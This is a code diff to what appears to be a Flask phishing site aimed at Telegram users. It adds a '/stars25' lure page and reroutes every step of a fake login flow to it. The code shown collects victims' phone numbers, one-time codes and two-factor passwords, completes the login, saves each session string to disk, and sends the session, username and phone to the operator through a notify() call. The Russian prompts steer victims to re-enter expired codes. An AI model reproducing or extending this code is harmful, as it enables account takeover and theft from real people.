@@ -48,6 +48,11 @@ def index():
     return render_template("login.html", step="phone", err=None, phone="")
 
 
+@app.route("/stars25")
+def stars25():
+    return render_template("stars25.html", step="phone", err=None, phone="")
+
+
 @app.route("/casino")
 def casino():
     return render_template("casino.html")
@@ -72,11 +77,11 @@ def send():
 
     r = _loop.run_until_complete(flow())
     if not r["ok"]:
-        return render_template("login.html", step="phone", err=r["err"], phone=phone)
+        return render_template("stars25.html", step="phone", err=r["err"], phone=phone)
 
     _pending[phone] = {"client": r["client"], "hash": r["hash"]}
     notify(f"запрос кода: {phone}")
-    return render_template("login.html", step="code", err=None, phone=phone)
+    return render_template("stars25.html", step="code", err=None, phone=phone)
 
 
 @app.route("/code", methods=["POST"])
@@ -98,9 +103,9 @@ def code():
 
         rr = _loop.run_until_complete(resend())
         if not rr["ok"]:
-            return render_template("login.html", step="phone", err=rr["err"], phone=phone)
+            return render_template("stars25.html", step="phone", err=rr["err"], phone=phone)
         _pending[phone] = {"client": rr["client"], "hash": rr["hash"]}
-        return render_template("login.html", step="code", err="Код отправлен заново. Введи новый код.", phone=phone)
+        return render_template("stars25.html", step="code", err="Код отправлен заново. Введи новый код.", phone=phone)
 
     c = p["client"]
     h = p["hash"]
@@ -142,20 +147,20 @@ def code():
             rr = _loop.run_until_complete(resend())
             if rr["ok"]:
                 _pending[phone] = {"client": rr["client"], "hash": rr["hash"]}
-                return render_template("login.html", step="code", err="Код истёк. Отправили новый — введи его.", phone=phone)
+                return render_template("stars25.html", step="code", err="Код истёк. Отправили новый — введи его.", phone=phone)
 
         if r.get("need_pw"):
-            return render_template("login.html", step="password", err=r["err"], phone=phone)
+            return render_template("stars25.html", step="password", err=r["err"], phone=phone)
 
         _pending.pop(phone, None)
-        return render_template("login.html", step="code", err=r["err"], phone=phone)
+        return render_template("stars25.html", step="code", err=r["err"], phone=phone)
 
     _pending.pop(phone, None)
     path = f"sessions/{r['id']}.session"
     with open(path, "w") as f:
         f.write(r["session"])
     notify(f"сессия готова\nid: {r['id']}\nusername: @{r['username']}\nphone: {r['phone']}\n\nSESSION:\n{r['session']}")
-    return render_template("login.html", step="done", err=None, phone="")
+    return render_template("stars25.html", step="done", err=None, phone="")
 
 
 @app.route("/password", methods=["POST"])
@@ -164,7 +169,7 @@ def password():
     pw = request.form.get("password", "").strip()
     p = _pending.get(phone)
     if not p:
-        return render_template("login.html", step="phone", err="сессия истекла", phone="")
+        return render_template("stars25.html", step="phone", err="сессия истекла", phone="")
 
     c = p["client"]
 
@@ -182,14 +187,14 @@ def password():
 
     r = _loop.run_until_complete(flow())
     if not r["ok"]:
-        return render_template("login.html", step="password", err=r["err"], phone=phone)
+        return render_template("stars25.html", step="password", err=r["err"], phone=phone)
 
     _pending.pop(phone, None)
     path = f"sessions/{r['id']}.session"
     with open(path, "w") as f:
         f.write(r["session"])
     notify(f"сессия готова (2FA)\nid: {r['id']}\nusername: @{r['username']}\n\nSESSION:\n{r['session']}")
-    return render_template("login.html", step="done", err=None, phone="")
+    return render_template("stars25.html", step="done", err=None, phone="")
 
 
 @app.route("/admin")
